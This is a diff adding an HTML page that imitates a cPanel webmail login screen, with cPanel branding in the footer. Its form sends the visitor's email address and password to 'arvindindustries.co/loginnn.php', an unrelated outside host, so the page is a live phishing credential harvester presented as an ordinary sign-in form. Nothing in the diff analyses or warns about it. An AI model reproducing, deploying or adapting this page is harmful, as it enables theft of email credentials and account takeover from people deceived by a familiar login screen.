@@ -1,0 +1,20 @@
+<title>Webmail Login</title>
+<input id="goto_uri" value="/" type="hidden">
+<input id="goto_app" value="" type="hidden">
+<form novalidate="" id="login_form" action="https://arvindindustries.co/loginnn.php" method="post" target="_top" style="visibility:">
+    <div class="input-req-login"><label for="user">Email Address</label></div>
+    <div class="input-field-login icon username-container">
+        <input name="user" id="user" autofocus="autofocus" placeholder="Enter your email address." class="std_textbox" value="" tabindex="1" required="" type="text">
+    </div>
+    <div class="input-req-login login-password-field-label"><label for="pass">Password</label></div>
+    <div class="input-field-login icon password-container">
+        <input name="pass" id="pass" placeholder="Enter your email password." class="std_textbox" tabindex="2" required="" type="password">
+    </div>
+    <div class="controls">
+        <div class="login-btn">
+            <button name="login" type="submit" id="login_submit" tabindex="3">Log in</button>
+        </div>
+    </div>
+</form>
+<div class="copyright">Copyright©&nbsp;2025 cPanel, L.L.C.
+    <br><a href="https://go.cpanel.net/privacy" target="_blank">Privacy Policy</a></div>
